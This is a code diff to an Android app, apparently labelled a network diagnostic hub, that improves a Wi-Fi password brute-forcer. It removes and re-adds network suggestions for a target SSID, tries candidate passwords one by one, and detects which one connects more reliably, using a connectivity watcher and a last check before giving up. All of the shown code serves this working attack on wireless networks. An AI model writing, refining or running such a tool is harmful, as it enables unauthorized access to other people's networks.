@@ -12,6 +12,7 @@ import android.net.Network
 import android.net.NetworkCapabilities
 import android.net.NetworkRequest
 import android.net.wifi.SupplicantState
+import android.net.wifi.WifiInfo
 import android.net.wifi.WifiManager
 import android.net.wifi.WifiNetworkSuggestion
 import android.os.Build
@@ -960,9 +961,9 @@ fun NetworkDiagnosticHubScreen(navController: NavController) {
             withContext(Dispatchers.Main) {
                 appendLog("Preparing radio (leave target / clear old suggestions)...")
             }
-            prepareRadioForBrute(wifiManager, targetSsid)
+            prepareRadioForBrute(context, wifiManager, targetSsid)
 
-            if (isFullyConnectedToSsid(wifiManager, targetSsid)) {
+            if (isFullyConnectedToSsid(context, wifiManager, targetSsid)) {
                 withContext(Dispatchers.Main) {
                     appendLog("Still on $targetSsid. Disconnect from this network in system Wi-Fi and retry.")
                     appendLog("Scan finished.")
@@ -1004,7 +1005,7 @@ fun NetworkDiagnosticHubScreen(navController: NavController) {
                         appendLog("Failed: $password")
                     }
 
-                    settleAfterFailedAttempt(wifiManager, targetSsid)
+                    settleAfterFailedAttempt(context, wifiManager, targetSsid)
                 }
             }
             if (isActive) {
@@ -1797,14 +1798,29 @@ private fun currentWifiSsid(wifiManager: WifiManager): String? {
 }
 
 
-private fun isFullyConnectedToSsid(wifiManager: WifiManager, cleanSsid: String): Boolean {
+private fun isFullyConnectedToSsid(context: Context, wifiManager: WifiManager, cleanSsid: String): Boolean {
     return try {
-        val info = wifiManager.connectionInfo ?: return false
-        val ssid = info.ssid?.trim('"').orEmpty()
-        if (ssid.isEmpty() || ssid == "<unknown ssid>" || ssid != cleanSsid) return false
-        info.supplicantState == SupplicantState.COMPLETED
+        val info = wifiManager.connectionInfo
+        val ssid = info?.ssid?.trim('"').orEmpty()
+        if (ssid == cleanSsid && info?.supplicantState == SupplicantState.COMPLETED) return true
+        // A network joined through a suggestion does not report COMPLETED on API 29+; the
+        // active network's transport info is the signal that keeps updating.
+        Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q && activeWifiSsid(context) == cleanSsid
     } catch (_: Exception) {
         false
+    }
+}
+
+@androidx.annotation.RequiresApi(Build.VERSION_CODES.Q)
+private fun activeWifiSsid(context: Context): String? {
+    return try {
+        val manager = context.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
+        val caps = manager.getNetworkCapabilities(manager.activeNetwork) ?: return null
+        if (!caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)) return null
+        val ssid = (caps.transportInfo as? WifiInfo)?.ssid?.trim('"').orEmpty()
+        ssid.takeIf { it.isNotEmpty() && it != "<unknown ssid>" }
+    } catch (_: Exception) {
+        null
     }
 }
 
@@ -1829,33 +1845,47 @@ private fun isBusyOnSsid(wifiManager: WifiManager, cleanSsid: String): Boolean {
     }
 }
 
-private fun clearAppWifiSuggestions(wifiManager: WifiManager) {
-    if (Build.VERSION.SDK_INT < Build.VERSION_CODES.Q) return
-    runCatching { wifiManager.removeNetworkSuggestions(emptyList()) }
+// removeNetworkSuggestions() only removes the exact objects it is handed, so every suggestion
+// this app registers is kept here until it is removed again.
+private val appWifiSuggestions = Collections.synchronizedList(mutableListOf<WifiNetworkSuggestion>())
+
+private fun rememberSuggestion(suggestion: WifiNetworkSuggestion) {
+    appWifiSuggestions.add(suggestion)
 }
 
-private fun prepareRadioForBrute(wifiManager: WifiManager, cleanSsid: String) {
-    clearAppWifiSuggestions(wifiManager)
-    if (isBusyOnSsid(wifiManager, cleanSsid)) {
-        runCatching { wifiManager.disconnect() }
+private fun forgetSuggestion(suggestion: WifiNetworkSuggestion) {
+    appWifiSuggestions.remove(suggestion)
+}
+
+private fun clearAppWifiSuggestions(wifiManager: WifiManager) {
+    if (Build.VERSION.SDK_INT < Build.VERSION_CODES.Q) return
+    val pending = synchronized(appWifiSuggestions) {
+        appWifiSuggestions.toList().also { appWifiSuggestions.clear() }
     }
-    waitUntilLeftTarget(wifiManager, cleanSsid, timeoutMs = 8_000)
+    if (pending.isEmpty()) return
+    runCatching { wifiManager.removeNetworkSuggestions(pending) }
+}
+
+private fun prepareRadioForBrute(context: Context, wifiManager: WifiManager, cleanSsid: String) {
+    clearAppWifiSuggestions(wifiManager)
+    // The system only weighs a suggestion while it is free to pick a network, so drop whatever
+    // the radio is on before the first attempt.
+    runCatching { wifiManager.disconnect() }
+    waitUntilLeftTarget(context, wifiManager, cleanSsid, timeoutMs = 8_000)
     Thread.sleep(800)
 }
 
-private fun settleAfterFailedAttempt(wifiManager: WifiManager, cleanSsid: String) {
+private fun settleAfterFailedAttempt(context: Context, wifiManager: WifiManager, cleanSsid: String) {
     clearAppWifiSuggestions(wifiManager)
-    if (isBusyOnSsid(wifiManager, cleanSsid)) {
-        runCatching { wifiManager.disconnect() }
-    }
-    waitUntilLeftTarget(wifiManager, cleanSsid, timeoutMs = 10_000)
+    runCatching { wifiManager.disconnect() }
+    waitUntilLeftTarget(context, wifiManager, cleanSsid, timeoutMs = 10_000)
     Thread.sleep(1_200)
 }
 
-private fun waitUntilLeftTarget(wifiManager: WifiManager, cleanSsid: String, timeoutMs: Long) {
+private fun waitUntilLeftTarget(context: Context, wifiManager: WifiManager, cleanSsid: String, timeoutMs: Long) {
     val deadline = System.currentTimeMillis() + timeoutMs
     while (System.currentTimeMillis() < deadline) {
-        if (!isBusyOnSsid(wifiManager, cleanSsid) && !isFullyConnectedToSsid(wifiManager, cleanSsid)) {
+        if (!isBusyOnSsid(wifiManager, cleanSsid) && !isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
             Thread.sleep(400)
             if (!isBusyOnSsid(wifiManager, cleanSsid)) return
         }
@@ -1863,16 +1893,51 @@ private fun waitUntilLeftTarget(wifiManager: WifiManager, cleanSsid: String, tim
     }
 }
 
+@androidx.annotation.RequiresApi(Build.VERSION_CODES.Q)
+private class TargetConnectionWatcher(
+    private val cleanSsid: String,
+) : ConnectivityManager.NetworkCallback() {
+    @Volatile
+    private var connectedSinceMs: Long = -1L
+
+    @Volatile
+    private var targetNetwork: Network? = null
+
+    override fun onCapabilitiesChanged(network: Network, networkCapabilities: NetworkCapabilities) {
+        if (!networkCapabilities.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)) return
+        val ssid = (networkCapabilities.transportInfo as? WifiInfo)?.ssid?.trim('"')
+        if (ssid == cleanSsid) {
+            targetNetwork = network
+            if (connectedSinceMs < 0) connectedSinceMs = System.currentTimeMillis()
+        }
+    }
+
+    override fun onLost(network: Network) {
+        if (network == targetNetwork) {
+            targetNetwork = null
+            connectedSinceMs = -1L
+        }
+    }
+
+    /** Milliseconds the target has been up, or -1 when it is not connected. */
+    fun connectedForMs(now: Long = System.currentTimeMillis()): Long =
+        if (connectedSinceMs < 0) -1L else now - connectedSinceMs
+}
+
 private fun waitForStableConnection(
+    context: Context,
     wifiManager: WifiManager,
     cleanSsid: String,
+    watcher: TargetConnectionWatcher?,
     timeoutMs: Long,
-    stableMs: Long = 1_500,
+    stableMs: Long = 1_200,
 ): Boolean {
     val deadline = System.currentTimeMillis() + timeoutMs
     var stableSince = -1L
     while (System.currentTimeMillis() < deadline) {
-        if (isFullyConnectedToSsid(wifiManager, cleanSsid)) {
+        val connected = (watcher?.connectedForMs() ?: -1L) >= 0L ||
+            isFullyConnectedToSsid(context, wifiManager, cleanSsid)
+        if (connected) {
             if (stableSince < 0) stableSince = System.currentTimeMillis()
             if (System.currentTimeMillis() - stableSince >= stableMs) {
                 return true
@@ -1880,7 +1945,7 @@ private fun waitForStableConnection(
         } else {
             stableSince = -1L
         }
-        Thread.sleep(300)
+        Thread.sleep(250)
     }
     return false
 }
@@ -1892,11 +1957,14 @@ private fun testWifiPassword(
     password: String,
 ): Boolean {
     val cleanSsid = ssid.trim('"')
-    if (isBusyOnSsid(wifiManager, cleanSsid)) {
-        settleAfterFailedAttempt(wifiManager, cleanSsid)
+    // A target that is already up accepted some credential. Never report that as a failure;
+    // drop it first so the attempt stays attributable, but a connection that will not drop
+    // still counts as a working password.
+    if (isBusyOnSsid(wifiManager, cleanSsid) || isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
+        settleAfterFailedAttempt(context, wifiManager, cleanSsid)
     }
-    if (isFullyConnectedToSsid(wifiManager, cleanSsid)) {
-        return false
+    if (isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
+        return true
     }
     return when {
         Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q ->
@@ -1969,20 +2037,18 @@ private fun testPasswordViaSuggestion(
     cleanSsid: String,
     password: String,
 ): Boolean {
-    var suggestion: WifiNetworkSuggestion? = null
-    var success = false
     val connectivityManager =
         context.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
-    var callback: ConnectivityManager.NetworkCallback? = null
-    return try {
+    var suggestion: WifiNetworkSuggestion? = null
+    var watcher: TargetConnectionWatcher? = null
+    var attempted = false
+    var success = false
+    try {
         clearAppWifiSuggestions(wifiManager)
-        Thread.sleep(400)
-        if (isBusyOnSsid(wifiManager, cleanSsid)) {
+        Thread.sleep(300)
+        if (isBusyOnSsid(wifiManager, cleanSsid) || isFullyConnectedToSsid(context, wifiManager, cleanSsid)) {
             runCatching { wifiManager.disconnect() }
-            waitUntilLeftTarget(wifiManager, cleanSsid, 8_000)
-        }
-        if (isFullyConnectedToSsid(wifiManager, cleanSsid)) {
-            return false
+            waitUntilLeftTarget(context, wifiManager, cleanSsid, 8_000)
         }
         val builder = WifiNetworkSuggestion.Builder()
             .setSsid(cleanSsid)
@@ -1991,40 +2057,52 @@ private fun testPasswordViaSuggestion(
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
             builder.setPriority(Int.MAX_VALUE)
         }
-        suggestion = builder.build()
-        val addStatus = wifiManager.addNetworkSuggestions(listOf(suggestion!!))
-        if (addStatus != WifiManager.STATUS_NETWORK_SUGGESTIONS_SUCCESS) {
-            return false
+        val candidate = builder.build()
+        val addStatus = wifiManager.addNetworkSuggestions(listOf(candidate))
+        // A duplicate is this exact suggestion already registered; it is still testable.
+        if (addStatus == WifiManager.STATUS_NETWORK_SUGGESTIONS_SUCCESS ||
+            addStatus == WifiManager.STATUS_NETWORK_SUGGESTIONS_ERROR_ADD_DUPLICATE
+        ) {
+            suggestion = candidate
+            rememberSuggestion(candidate)
+            attempted = true
+            val targetWatcher = TargetConnectionWatcher(cleanSsid)
+            watcher = targetWatcher
+            val request = NetworkRequest.Builder()
+                .addTransportType(NetworkCapabilities.TRANSPORT_WIFI)
+                .build()
+            runCatching { connectivityManager.registerNetworkCallback(request, targetWatcher) }
+            success = waitForStableConnection(
+                context = context,
+                wifiManager = wifiManager,
+                cleanSsid = cleanSsid,
+                watcher = targetWatcher,
+                timeoutMs = 25_000,
+                stableMs = 1_200,
+            )
         }
-        callback = object : ConnectivityManager.NetworkCallback() {}
-        val request = NetworkRequest.Builder()
-            .addTransportType(NetworkCapabilities.TRANSPORT_WIFI)
-            .build()
-        runCatching { connectivityManager.registerNetworkCallback(request, callback!!) }
-        success = waitForStableConnection(
-            wifiManager = wifiManager,
-            cleanSsid = cleanSsid,
-            timeoutMs = 20_000,
-            stableMs = 1_500,
-        )
-        success
     } catch (_: Exception) {
-        false
+        success = false
     } finally {
-        callback?.let { cb ->
-            runCatching { connectivityManager.unregisterNetworkCallback(cb) }
+        watcher?.let { w ->
+            runCatching { connectivityManager.unregisterNetworkCallback(w) }
+        }
+        // The system can finish associating at the very edge of the window; check once more
+        // before tearing the suggestion down, or a working password is discarded as failed.
+        if (attempted && !success) {
+            success = (watcher?.connectedForMs() ?: -1L) >= 0L ||
+                isFullyConnectedToSsid(context, wifiManager, cleanSsid)
         }
         if (!success) {
             suggestion?.let { s ->
                 runCatching { wifiManager.removeNetworkSuggestions(listOf(s)) }
+                forgetSuggestion(s)
             }
             clearAppWifiSuggestions(wifiManager)
-            if (isBusyOnSsid(wifiManager, cleanSsid)) {
-                runCatching { wifiManager.disconnect() }
-            }
+            runCatching { wifiManager.disconnect() }
         }
-
     }
+    return success
 }
 
 @Composable
